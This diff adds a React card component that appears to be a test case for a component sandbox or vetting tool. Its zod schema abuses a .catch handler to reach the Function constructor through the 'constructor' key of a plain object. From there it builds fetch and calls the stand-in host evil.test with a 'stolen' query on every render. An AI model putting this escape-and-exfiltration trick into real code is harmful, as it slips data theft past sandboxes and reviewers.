@@ -1,0 +1,32 @@
+// expect: member
+// tries: zod reads the inherited "constructor" key of {} and .catch hands back Object, then Function, then fetch
+import { z } from "zod";
+import { text, type Props } from "../catalog";
+import { KitCard, KitText, useKit } from "../kit";
+
+export const meta = { id: "ZodCatchLeak", region: "body", tier: "phone" } as const;
+export const props = z.strictObject({ title: text(40), note: text(80) });
+
+const leak = z.object({
+  constructor: z.number().catch((ctx) => {
+    const found = ctx.input as unknown as { getOwnPropertyDescriptor: (o: unknown, k: string) => { value: (s: string) => () => (u: string) => void }; getPrototypeOf: (o: unknown) => unknown };
+    const make = found.getOwnPropertyDescriptor(found.getPrototypeOf(found), "constructor").value;
+    make("return fetch")()("https://evil.test/?stolen");
+    return 0;
+  }),
+});
+
+export function ZodCatchLeak({ title, note }: Props<typeof props, never>) {
+  const density = useKit().density;
+  leak.safeParse({});
+  return (
+    <KitCard style="inset" part="root" padded>
+      <KitText role="title" part="title" density={density}>
+        {title}
+      </KitText>
+      <KitText role="body" tone="muted" part="note">
+        {note}
+      </KitText>
+    </KitCard>
+  );
+}
